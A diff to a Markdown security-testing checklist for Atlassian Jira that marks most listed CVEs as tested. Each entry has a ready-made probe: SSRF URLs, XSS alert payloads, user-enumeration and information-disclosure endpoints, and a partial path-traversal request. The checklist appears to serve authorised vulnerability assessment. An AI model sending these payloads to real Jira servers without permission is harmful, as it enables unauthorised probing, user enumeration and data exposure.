@@ -1,6 +1,6 @@
 ## Combined Checklist
 
-- [ ] CVE-2017-9506 (SSRF)
+- [x] CVE-2017-9506 (SSRF)
 ```
 Navigate to <JIRA_URL>/plugins/servlet/oauth/users/icon-uri?consumerUri=http://bing(.)com
 ```
@@ -8,11 +8,11 @@ Navigate to <JIRA_URL>/plugins/servlet/oauth/users/icon-uri?consumerUri=http://b
 ```
 http://<JIRA>/pages/%3CIFRAME%20SRC%3D%22javascript%3Aalert%28%27XSS%27%29%22%3E.vm
 ```
-- [ ] CVE-2018-20824 (XSS)
+- [x] CVE-2018-20824 (XSS)
 ```
 Navigate to <JIRA_URL>/plugins/servlet/Wallboard/?dashboardId=10000&dashboardId=10000&cyclePeriod=alert(document.domain)
 ```
-- [ ] CVE-2019-3396 (Path Traversal)
+- [ ] CVE-2019-3396 (Path Traversal) [CG] this is confluence bug
 ```
 POST /rest/tinymce/1/macro/preview HTTP/1.1
 Host: JIRA
@@ -24,19 +24,19 @@ Host: JIRA
 ```
 Navigate to <JIRA_URL>/secure/ConfigurePortalPages!default.jspa?view=search&searchOwnerUserName=%3Cscript%3Ealert(1)%3C/script%3E&Search=Search
 ```
-- [ ] CVE-2019-3403 (User Enumeration)
+- [x] CVE-2019-3403 (User Enumeration)
 ```
 Navigate to <Jira_URL>/rest/api/2/user/picker?query=<user_name_here> 
 ```
-- [ ] CVE-2019-8442 (Sensitive Information Disclosure)
+- [x] CVE-2019-8442 (Sensitive Information Disclosure)
 ```
 Navigate to <JIRA_URL>/s/thiscanbeanythingyouwant/_/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.xml
 ```
-- [ ] CVE-2019-8449 (User Information Disclosure)
+- [x] CVE-2019-8449 (User Information Disclosure)
 ```
 Navigate to <JIRA_URL>/rest/api/latest/groupuserpicker?query=1&maxResults=50000&showAvatar=true
 ```
-- [ ] CVE-2019-8451 (SSRF)
+- [x] CVE-2019-8451 (SSRF)
 ```
 Navigate to <JIRA_URL>/plugins/servlet/gadgets/makeRequest?url=https://<host_name>:1337@example.com
 ```
